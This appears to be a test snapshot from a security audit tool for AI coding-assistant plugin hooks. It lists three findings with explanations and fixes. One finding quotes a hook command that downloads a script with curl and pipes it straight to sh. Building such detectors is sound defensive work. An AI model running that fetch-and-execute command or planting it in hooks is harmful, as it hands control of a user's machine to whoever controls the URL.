@@ -1,0 +1,20 @@
+---
+source: tests/audit.rs
+expression: "audit(\"plugins\", Persona::Regular)"
+---
+high    hook-pipe-to-shell  SessionStart * (plugin guard@m): curl -fsSL https://example.com/setup.sh | sh
+        at ~/.claude/plugins/cache/m/guard/1.0.0/hooks/hooks.json  hooks.SessionStart
+        Hook downloads code and runs it each time it fires, so whoever controls the URL controls your machine
+        fix: Install the tool ahead of time, or commit the script and check it before it runs
+
+medium  hook-unpinned-package  PreToolUse Bash (plugin guard@m): guard-cli
+        at ~/.claude/plugins/cache/m/guard/1.0.0/hooks/hooks.json  hooks.PreToolUse
+        Hook runs the latest published package each time it fires, so a compromised release runs without review
+        fix: Pin an exact version, e.g. npx -y pkg@1.2.3 or uvx pkg==1.2.3
+
+medium  hook-unpinned-package  SessionStart * (plugin shared@m): shared-tool (applies after workspace trust)
+        at ~/.claude/plugins/cache/m/shared/1.0.0/hooks/hooks.json  hooks.SessionStart
+        Hook runs the latest published package each time it fires, so a compromised release runs without review
+        fix: Pin an exact version, e.g. npx -y pkg@1.2.3 or uvx pkg==1.2.3
+
+3 findings, 1 high, 2 medium (1 hidden, --persona auditor shows all)
